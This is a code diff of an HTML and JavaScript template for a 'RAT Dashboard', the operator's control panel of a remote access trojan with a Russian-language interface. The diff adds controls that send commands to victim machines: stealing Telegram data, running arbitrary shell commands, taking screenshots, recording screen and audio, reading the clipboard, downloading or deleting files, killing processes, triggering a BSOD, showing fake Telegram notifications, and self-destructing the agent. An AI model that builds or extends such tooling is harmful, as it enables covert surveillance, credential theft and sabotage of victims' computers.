@@ -6,105 +6,655 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>RAT Dashboard</title>
     <link rel="stylesheet" href="{{ url_for('static', filename='css/style.css') }}">
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
     <script src="https://cdn.socket.io/4.6.0/socket.io.min.js"></script>
 </head>
 
 <body class="dashboard-page">
-    <!-- Header -->
-    <header class="header">
-        <h1>Connected Devices</h1>
-        <div class="user-badge">
-            <span>👤 {{ username }}</span>
-            <a href="{{ url_for('logout') }}" class="logout-btn">Выход</a>
-        </div>
-    </header>
-
-    <!-- Table Header -->
-    <div class="table-header">
-        <div class="col col-icon"></div>
-        <div class="col col-status">Status</div>
-        <div class="col col-name">Device Name</div>
-        <div class="col col-ip">IP Address</div>
-        <div class="col col-os">Operating System</div>
-        <div class="col col-last">Last Seen</div>
+    <!-- Context Menu -->
+    <div class="context-menu" id="contextMenu">
+        <div class="context-item" onclick="downloadItem()">Скачать</div>
+        <div class="context-item" onclick="renameItem()">Переименовать</div>
+        <div class="context-item danger" onclick="deleteItem()">Удалить</div>
     </div>
 
-    <!-- PC List -->
-    <div class="pc-list" id="pcList">
-        {% for pc_id, pc in pcs.items() %}
-        <div class="pc-row" data-pc-id="{{ pc.pc_id }}">
-            <div class="col col-icon">🖥</div>
-            <div class="col col-status">
-                <span class="status-dot {{ 'online' if pc.is_online else 'offline' }}"></span>
-                <span class="status-text">{{ 'Online' if pc.is_online else 'Offline' }}</span>
+    <!-- Main View: PC List -->
+    <div id="mainView">
+        <header class="header">
+            <h1>Connected Devices</h1>
+            <div class="user-badge">
+                <span class="connection-status" id="connectionStatus">Connecting...</span>
+                <span>{{ username }}</span>
+                <a href="{{ url_for('logout') }}" class="logout-btn">Выход</a>
             </div>
-            <div class="col col-name">{{ pc.name or pc.pc_id }}</div>
-            <div class="col col-ip">{{ pc.ip_address }}</div>
-            <div class="col col-os">{{ pc.os_info }}</div>
-            <div class="col col-last">{{ pc.last_online }}</div>
+        </header>
+
+        <div class="table-header">
+            <div class="col col-icon"></div>
+            <div class="col col-status">Status</div>
+            <div class="col col-name">Device Name</div>
+            <div class="col col-ip">IP Address</div>
+            <div class="col col-os">Operating System</div>
+            <div class="col col-last">Last Seen</div>
         </div>
-        {% else %}
-        <div class="empty-state" id="emptyState">
-            <p>No devices connected</p>
+
+        <div class="pc-list" id="pcList">
+            <div class="empty-state" id="emptyState">
+                <p>Waiting for devices...</p>
+            </div>
         </div>
-        {% endfor %}
+    </div>
+
+    <!-- Full-Screen PC Control Panel -->
+    <div id="pcControlView" class="pc-control-view hidden">
+        <div class="control-header glass-panel">
+            <button class="back-btn" onclick="closePCControl()">← Назад</button>
+            <div class="pc-info">
+                <h2 id="pcName">PC Name</h2>
+                <div class="pc-meta">
+                    <span id="pcStatus" class="status-badge online">Online</span>
+                    <span id="pcIp">192.168.1.1</span>
+                    <span id="pcOs">Windows 10</span>
+                </div>
+            </div>
+            <div class="header-actions">
+                <button class="quick-action" onclick="sendQuickCmd('screenshot')" title="Скриншот">Скрин</button>
+                <button class="quick-action" onclick="sendQuickCmd('full_report')" title="Отчёт">Отчёт</button>
+            </div>
+        </div>
+
+        <div class="tabs-container glass-panel">
+            <button class="tab active" data-tab="power">Питание</button>
+            <button class="tab" data-tab="fun">Приколы</button>
+            <button class="tab" data-tab="sound">Звук</button>
+            <button class="tab" data-tab="security">Безопасность</button>
+            <button class="tab" data-tab="network">Сеть</button>
+            <button class="tab" data-tab="clipboard">Буфер</button>
+            <button class="tab" data-tab="media">Мультимедиа</button>
+            <button class="tab" onclick="window.open('/desktop/' + currentPcId, '_blank')">Приложения ↗</button>
+            <button class="tab" data-tab="system">Система</button>
+        </div>
+
+        <div class="tab-content-container">
+            <!-- Power Tab -->
+            <div class="tab-content glass-panel active" id="tab-power">
+                <h3>Управление питанием</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="confirmCmd('lock', 'Заблокировать экран?')">Блокировка</button>
+                    <button class="action-btn" onclick="confirmCmd('shutdown', 'Выключить ПК?')">Выключение</button>
+                    <button class="action-btn"
+                        onclick="confirmCmd('restart', 'Перезагрузить ПК?')">Перезагрузка</button>
+                    <button class="action-btn danger" onclick="confirmCmd('bsod', 'Вызвать BSOD?')">BSOD</button>
+                </div>
+            </div>
+
+            <!-- Fun Tab -->
+            <div class="tab-content glass-panel" id="tab-fun">
+                <h3>Приколы</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="sendFakeTelegram()">Fake Telegram</button>
+                    <button class="action-btn"
+                        onclick="promptCmd('show_message', 'Текст сообщения:', 'text')">Сообщение</button>
+                    <button class="action-btn" onclick="sendCmd('minimize')">Свернуть всё</button>
+                    <button class="action-btn" onclick="promptCmd('open_url', 'URL для открытия:', 'url')">Открыть
+                        URL</button>
+                </div>
+            </div>
+
+            <!-- Sound Tab -->
+            <div class="tab-content glass-panel" id="tab-sound">
+                <h3>Управление звуком</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="sendCmd('vol_max')">Громкость MAX</button>
+                    <button class="action-btn" onclick="sendCmd('vol_min')">Громкость MIN</button>
+                </div>
+            </div>
+
+            <!-- Security Tab -->
+            <div class="tab-content glass-panel" id="tab-security">
+                <h3>Безопасность</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="sendCmd('steal_telegram')">Steal Telegram</button>
+                    <button class="action-btn danger"
+                        onclick="confirmCmd('selfdestruct', 'Удалить агента?')">Самоуничтожение</button>
+                    <button class="action-btn" onclick="sendCmd('uninstall')">Удалить автозапуск</button>
+                    <button class="action-btn" onclick="sendCmd('reinstall')">Переустановить</button>
+                </div>
+            </div>
+
+            <!-- Network Tab -->
+            <div class="tab-content glass-panel" id="tab-network">
+                <h3>Сеть</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="promptCmd('open_url', 'URL для открытия:', 'url')">Открыть
+                        URL</button>
+                    <button class="action-btn" onclick="sendCmd('full_report')">Информация о системе</button>
+                </div>
+            </div>
+
+            <!-- Clipboard Tab -->
+            <div class="tab-content glass-panel" id="tab-clipboard">
+                <h3>Буфер обмена</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="sendCmd('clipboard_get')">Получить буфер</button>
+                    <button class="action-btn"
+                        onclick="promptCmd('clipboard_set', 'Текст для буфера:', 'text')">Записать в буфер</button>
+                </div>
+            </div>
+
+            <!-- Media Tab -->
+            <div class="tab-content glass-panel" id="tab-media">
+                <h3>Мультимедиа</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="sendCmd('screenshot')">Скриншот</button>
+                    <button class="action-btn"
+                        onclick="promptCmd('record_screen', 'Длительность (сек):', 'duration')">Запись экрана</button>
+                    <button class="action-btn"
+                        onclick="promptCmd('record_audio', 'Длительность (сек):', 'duration')">Запись аудио</button>
+                    <button class="action-btn" onclick="sendScreamer()">Screamer</button>
+                </div>
+            </div>
+
+            <!-- Apps Tab (Desktop Environment) -->
+            <!-- Apps Tab - Moved to separate Desktop page -->
+
+            <!-- System Tab -->
+            <div class="tab-content glass-panel" id="tab-system">
+                <h3>Система</h3>
+                <div class="action-grid">
+                    <button class="action-btn" onclick="promptCmd('execute_cmd', 'Введите команду:', 'cmd')">Выполнить
+                        CMD</button>
+                    <button class="action-btn" onclick="sendCmd('processes')">Процессы</button>
+                    <button class="action-btn" onclick="sendCmd('full_report')">Полный отчёт</button>
+                    <button class="action-btn" onclick="sendCmd('install_ffmpeg')">Установить FFmpeg</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Result Panel -->
+        <div class="result-panel glass-panel" id="resultPanel">
+            <div class="result-header">
+                <h3>Результат</h3>
+                <button class="close-result" onclick="closeResult()">×</button>
+            </div>
+            <div class="result-body">
+                <pre id="resultContent">Ожидание команды...</pre>
+                <img id="resultImage" class="result-image" style="display: none;">
+            </div>
+        </div>
     </div>
 
     <script>
         const socket = io();
+        let currentPcId = null;
+        let currentPcData = null;
+        let pcsData = {};
+        let currentPath = 'C:\\';
+        let fileItems = [];
+        let selectedItem = null;
 
+        // Socket Events
         socket.on('connect', function () {
-            console.log('Connected to dashboard');
+            document.getElementById('connectionStatus').innerHTML = 'Connected';
+            document.getElementById('connectionStatus').classList.add('online');
             socket.emit('get_pcs');
         });
 
+        socket.on('disconnect', function () {
+            document.getElementById('connectionStatus').innerHTML = 'Disconnected';
+            document.getElementById('connectionStatus').classList.remove('online');
+        });
+
+        socket.on('pcs_update', function (data) {
+            data.pcs.forEach(pc => pcsData[pc.pc_id] = pc);
+            updatePCList(data.pcs);
+        });
+
         socket.on('pc_online', function (pc) {
+            pcsData[pc.pc_id] = pc;
             updateOrAddPC(pc, true);
         });
 
         socket.on('pc_offline', function (data) {
+            if (pcsData[data.pc_id]) pcsData[data.pc_id].is_online = false;
             updatePCStatus(data.pc_id, false);
         });
 
-        socket.on('pcs_list', function (data) {
-            data.pcs.forEach(pc => updateOrAddPC(pc, pc.is_online));
+        socket.on('command_result', function (data) {
+            handleCommandResult(data.command, data.result);
         });
 
-        function updateOrAddPC(pc, isOnline) {
+        // PC List Functions
+        function updatePCList(pcs) {
             const list = document.getElementById('pcList');
-            const emptyState = document.getElementById('emptyState');
-            if (emptyState) emptyState.remove();
-
-            let row = document.querySelector(`[data-pc-id="${pc.pc_id}"]`);
-
-            if (!row) {
-                row = document.createElement('div');
-                row.className = 'pc-row';
-                row.dataset.pcId = pc.pc_id;
-                list.appendChild(row);
+            list.innerHTML = '';
+            if (pcs.length === 0) {
+                list.innerHTML = '<div class="empty-state"><p>No devices connected</p></div>';
+                return;
             }
+            pcs.forEach(pc => list.appendChild(createPCRow(pc)));
+        }
 
+        function createPCRow(pc) {
+            const row = document.createElement('div');
+            row.className = 'pc-row';
+            row.dataset.pcId = pc.pc_id;
+            row.onclick = () => openPCControl(pc);
             row.innerHTML = `
-                <div class="col col-icon">🖥</div>
+                <div class="col col-icon">PC</div>
                 <div class="col col-status">
-                    <span class="status-dot ${isOnline ? 'online' : 'offline'}"></span>
-                    <span class="status-text">${isOnline ? 'Online' : 'Offline'}</span>
+                    <span class="status-dot ${pc.is_online ? 'online' : 'offline'}"></span>
+                    <span>${pc.is_online ? 'Online' : 'Offline'}</span>
                 </div>
                 <div class="col col-name">${pc.name || pc.pc_id}</div>
                 <div class="col col-ip">${pc.ip_address || 'Unknown'}</div>
                 <div class="col col-os">${pc.os_info || ''}</div>
-                <div class="col col-last">${pc.last_online || 'Now'}</div>
+                <div class="col col-last">${pc.last_online || 'Unknown'}</div>
             `;
+            return row;
+        }
+
+        function updateOrAddPC(pc, isOnline) {
+            pc.is_online = isOnline;
+            const list = document.getElementById('pcList');
+            const empty = list.querySelector('.empty-state');
+            if (empty) empty.remove();
+            let row = document.querySelector(`[data-pc-id="${pc.pc_id}"]`);
+            if (row) row.remove();
+            list.insertBefore(createPCRow(pc), list.firstChild);
         }
 
         function updatePCStatus(pcId, isOnline) {
             const row = document.querySelector(`[data-pc-id="${pcId}"]`);
             if (row) {
                 const dot = row.querySelector('.status-dot');
-                const text = row.querySelector('.status-text');
                 dot.className = `status-dot ${isOnline ? 'online' : 'offline'}`;
-                text.textContent = isOnline ? 'Online' : 'Offline';
+                row.querySelector('.col-status span:last-child').textContent = isOnline ? 'Online' : 'Offline';
+            }
+        }
+
+        // PC Control Panel
+        function openPCControl(pc) {
+            currentPcId = pc.pc_id;
+            currentPcData = pc;
+            document.getElementById('pcName').textContent = pc.name || pc.pc_id;
+            document.getElementById('pcIp').textContent = pc.ip_address || 'Unknown';
+            document.getElementById('pcOs').textContent = pc.os_info || 'Unknown';
+            const statusBadge = document.getElementById('pcStatus');
+            statusBadge.textContent = pc.is_online ? 'Online' : 'Offline';
+            statusBadge.className = `status-badge ${pc.is_online ? 'online' : 'offline'}`;
+            document.getElementById('mainView').classList.add('hidden');
+            document.getElementById('pcControlView').classList.remove('hidden');
+            switchTab('power');
+        }
+
+        function closePCControl() {
+            document.getElementById('pcControlView').classList.add('hidden');
+            document.getElementById('mainView').classList.remove('hidden');
+            currentPcId = null;
+        }
+
+        // Tabs
+        document.querySelectorAll('.tab').forEach(tab => {
+            tab.addEventListener('click', () => switchTab(tab.dataset.tab));
+        });
+
+        function switchTab(tabName) {
+            document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+            document.querySelector(`.tab[data-tab="${tabName}"]`).classList.add('active');
+            document.getElementById(`tab-${tabName}`).classList.add('active');
+        }
+
+        // Commands
+        function sendCmd(command, params = {}, showResult = true) {
+            if (!currentPcId) return;
+            if (showResult) {
+                document.getElementById('resultContent').textContent = 'Выполняется...';
+                document.getElementById('resultImage').style.display = 'none';
+                document.getElementById('resultPanel').classList.add('visible');
+            }
+            socket.emit('send_command', { pc_id: currentPcId, command: command, params: params });
+        }
+
+        function sendQuickCmd(command) { sendCmd(command); }
+
+        function promptCmd(command, promptText, paramName) {
+            const value = prompt(promptText);
+            if (value !== null && value.trim() !== '') {
+                const params = {};
+                params[paramName] = paramName === 'duration' ? (parseInt(value) || 10) : value;
+                sendCmd(command, params);
+            }
+        }
+
+        function confirmCmd(command, confirmText) {
+            if (confirm(confirmText)) sendCmd(command);
+        }
+
+        function sendFakeTelegram() {
+            const sender = prompt('Отправитель:', 'Telegram');
+            if (!sender) return;
+            const message = prompt('Сообщение:', 'You have a new message');
+            if (!message) return;
+            sendCmd('fake_telegram', { sender, message, app_name: sender, title: sender });
+        }
+
+        function sendScreamer() {
+            const duration = prompt('Длительность (сек):', '5');
+            if (duration) sendCmd('screamer', { duration: parseInt(duration) || 5 });
+        }
+
+        // Result handling
+        function handleCommandResult(command, result) {
+            if (command === 'list_dir') {
+                renderFileList(result);
+                return;
+            }
+            showResult(result);
+        }
+
+        function showResult(result) {
+            const content = document.getElementById('resultContent');
+            const image = document.getElementById('resultImage');
+            document.getElementById('resultPanel').classList.add('visible');
+            image.style.display = 'none';
+
+            if (result.error) {
+                content.textContent = 'Ошибка: ' + result.error;
+                content.style.color = '#ff6b6b';
+            } else if (result.filename && result.data) {
+                content.innerHTML = `
+                    <div style="text-align: center;">
+                        <div style="font-size: 16px; margin-bottom: 15px;">Файл готов: <b>${result.filename}</b></div>
+                        <a href="data:application/octet-stream;base64,${result.data}" 
+                           download="${result.filename}" 
+                           style="display: inline-block; padding: 10px 20px; text-decoration: none; background: var(--accent); color: #000; border-radius: 6px; font-weight: bold;">
+                           Скачать файл
+                        </a>
+                    </div>
+                `;
+                content.style.color = '#4ecdc4';
+            } else if (result.data && typeof result.data === 'string' && result.data.length > 500) {
+                image.src = 'data:image/png;base64,' + result.data;
+                image.style.display = 'block';
+                content.textContent = 'Скриншот получен';
+                content.style.color = '#4ecdc4';
+            } else if (result.output) {
+                content.textContent = result.output;
+                content.style.color = '#4ecdc4';
+            } else if (result.clipboard) {
+                content.textContent = 'Буфер обмена:\n\n' + result.clipboard;
+                content.style.color = '#4ecdc4';
+            } else if (result.processes) {
+                renderProcessList(result.processes);
+            } else if (result.status === "Process terminated") {
+                refreshProcesses();
+                // Don't show result panel for this
+                return;
+            } else {
+                content.textContent = JSON.stringify(result, null, 2);
+                content.style.color = '#4ecdc4';
+            }
+        }
+
+        function closeResult() {
+            document.getElementById('resultPanel').classList.remove('visible');
+        }
+
+        // File Manager
+        function refreshFiles() {
+            socket.emit('send_command', { pc_id: currentPcId, command: 'list_dir', params: {} });
+            document.getElementById('fileList').innerHTML = '<div class="file-empty">Загрузка...</div>';
+        }
+
+        function goUp() {
+            sendCmd('change_dir', { path: '..' }, false);
+            setTimeout(refreshFiles, 300);
+        }
+
+        function goToPath() {
+            const path = document.getElementById('pathInput').value.trim();
+            if (path) {
+                sendCmd('change_dir', { path: path }, false);
+                setTimeout(refreshFiles, 300);
+            }
+        }
+
+        function onPathKeydown(e) {
+            if (e.key === 'Enter') {
+                goToPath();
+            }
+        }
+
+        function navigateToFolder(folderName) {
+            sendCmd('change_dir', { path: folderName }, false);
+            setTimeout(refreshFiles, 300);
+        }
+
+        function renderFileList(result) {
+            const container = document.getElementById('fileList');
+            if (result.error) {
+                container.innerHTML = `<div class="file-empty">${result.error}</div>`;
+                return;
+            }
+
+            currentPath = result.cwd || currentPath;
+            document.getElementById('pathInput').value = currentPath;
+
+            const files = (result.files || '').trim().split('\n').filter(f => f);
+            fileItems = [];
+            container.innerHTML = '';
+
+            if (files.length === 0) {
+                container.innerHTML = '<div class="file-empty">Папка пуста</div>';
+                return;
+            }
+
+            files.forEach(file => {
+                const isDir = file.startsWith('[DIR]');
+                const name = file.replace('[DIR] ', '').replace('[FILE] ', '').trim();
+                if (!name) return;
+
+                fileItems.push({ name, isDir });
+
+                const item = document.createElement('div');
+                item.className = 'file-item' + (isDir ? ' folder' : '');
+                item.innerHTML = `<span class="file-icon">${isDir ? '[D]' : '[F]'}</span><span class="file-name">${name}</span>`;
+                item.dataset.name = name;
+                item.dataset.isDir = isDir;
+
+                // Double-click handler
+                item.addEventListener('dblclick', function (e) {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    if (isDir) {
+                        navigateToFolder(name);
+                    }
+                });
+
+                // Right-click handler
+                item.addEventListener('contextmenu', function (e) {
+                    e.preventDefault();
+                    selectedItem = { name, isDir };
+                    showContextMenu(e.pageX, e.pageY);
+                });
+
+                container.appendChild(item);
+            });
+        }
+
+        // Context Menu
+        function showContextMenu(x, y) {
+            const menu = document.getElementById('contextMenu');
+            menu.style.left = x + 'px';
+            menu.style.top = y + 'px';
+            menu.classList.add('visible');
+        }
+
+        function hideContextMenu() {
+            document.getElementById('contextMenu').classList.remove('visible');
+        }
+
+        document.addEventListener('click', hideContextMenu);
+
+        function downloadItem() {
+            if (!selectedItem) return;
+            hideContextMenu();
+            if (selectedItem.isDir) {
+                // Archive and download folder
+                sendCmd('archive_folder', { path: selectedItem.name });
+            } else {
+                sendCmd('download_file', { path: selectedItem.name });
+            }
+        }
+
+        function renameItem() {
+            if (!selectedItem) return;
+            hideContextMenu();
+            const newName = prompt('Новое имя:', selectedItem.name);
+            if (newName && newName !== selectedItem.name) {
+                sendCmd('rename_file', { old_path: selectedItem.name, new_path: newName });
+                setTimeout(refreshFiles, 300);
+            }
+        }
+
+        function deleteItem() {
+            if (!selectedItem) return;
+            hideContextMenu();
+            if (confirm(`Удалить "${selectedItem.name}"?`)) {
+                sendCmd('delete_file', { path: selectedItem.name });
+                setTimeout(refreshFiles, 300);
+            }
+        }
+
+        // Keyboard
+        document.addEventListener('keydown', function (e) {
+            if (e.key === 'Escape') {
+                hideContextMenu();
+                if (!document.getElementById('pcControlView').classList.contains('hidden')) {
+                    closePCControl();
+                }
+            }
+        });
+
+        // Window Manager logic removed (moved to desktop.html)
+        let activeWindow = null;
+        let isDragging = false;
+        let isResizing = false;
+        let dragOffsetX = 0;
+        let dragOffsetY = 0;
+        let initialWidth = 0;
+        let initialHeight = 0;
+
+        function openWindow(id) {
+            const win = document.getElementById('win-' + id);
+            win.style.display = 'block';
+            bringToFront(win);
+            if (id === 'explorer') refreshFiles();
+            if (id === 'taskmgr') refreshProcesses();
+        }
+
+        function closeWindow(id) {
+            document.getElementById('win-' + id).style.display = 'none';
+        }
+
+        function bringToFront(win) {
+            document.querySelectorAll('.window').forEach(w => w.style.zIndex = 10);
+            win.style.zIndex = 20;
+            activeWindow = win;
+        }
+
+        // Window Dragging & Resizing
+        document.querySelectorAll('.window').forEach(win => {
+            const header = win.querySelector('.window-header');
+            const resizeHandle = win.querySelector('.resize-handle');
+
+            win.addEventListener('mousedown', () => bringToFront(win));
+
+            header.addEventListener('mousedown', (e) => {
+                isDragging = true;
+                activeWindow = win;
+                dragOffsetX = e.clientX - win.offsetLeft;
+                dragOffsetY = e.clientY - win.offsetTop;
+            });
+
+            if (resizeHandle) {
+                resizeHandle.addEventListener('mousedown', (e) => {
+                    isResizing = true;
+                    activeWindow = win;
+                    dragOffsetX = e.clientX;
+                    dragOffsetY = e.clientY;
+                    initialWidth = win.offsetWidth;
+                    initialHeight = win.offsetHeight;
+                    e.stopPropagation();
+                });
+            }
+        });
+
+        document.addEventListener('mousemove', (e) => {
+            if (isDragging && activeWindow) {
+                activeWindow.style.left = (e.clientX - dragOffsetX) + 'px';
+                activeWindow.style.top = (e.clientY - dragOffsetY) + 'px';
+            }
+            if (isResizing && activeWindow) {
+                activeWindow.style.width = (initialWidth + (e.clientX - dragOffsetX)) + 'px';
+                activeWindow.style.height = (initialHeight + (e.clientY - dragOffsetY)) + 'px';
+            }
+        });
+
+        document.addEventListener('mouseup', () => {
+            isDragging = false;
+            isResizing = false;
+        });
+
+        // Task Manager Logic
+        function refreshProcesses() {
+            sendCmd('processes', {}, false);
+            document.getElementById('processList').innerHTML = '<div class="file-empty">Загрузка...</div>';
+        }
+
+        function renderProcessList(list) {
+            const container = document.getElementById('processList');
+            container.innerHTML = '';
+
+            if (!list || list.length === 0) {
+                container.innerHTML = '<div class="file-empty">Нет процессов</div>';
+                return;
+            }
+
+            const table = document.createElement('table');
+            table.style.width = '100%';
+            table.style.borderCollapse = 'collapse';
+            table.style.fontSize = '12px';
+
+            table.innerHTML = `
+                <tr style="text-align: left; background: rgba(255,255,255,0.05);">
+                    <th style="padding: 8px;">PID</th>
+                    <th style="padding: 8px;">Name</th>
+                    <th style="padding: 8px; text-align: right;">Action</th>
+                </tr>
+            `;
+
+            list.forEach(proc => {
+                const tr = document.createElement('tr');
+                tr.style.borderBottom = '1px solid rgba(255,255,255,0.05)';
+                tr.innerHTML = `
+                    <td style="padding: 6px 8px; color: var(--text-secondary);">${proc.pid}</td>
+                    <td style="padding: 6px 8px;">${proc.name}</td>
+                    <td style="padding: 6px 8px; text-align: right;">
+                        <button onclick="killProcess(${proc.pid})" style="background: rgba(239,68,68,0.2); color: #f87171; border: none; padding: 4px 8px; border-radius: 4px; cursor: pointer;">Kill</button>
+                    </td>
+                `;
+                table.appendChild(tr);
+            });
+
+            container.appendChild(table);
+        }
+
+        function killProcess(pid) {
+            if (confirm('Завершить процесс ' + pid + '?')) {
+                sendCmd('kill_process', { pid: pid }, false);
             }
         }
     </script>
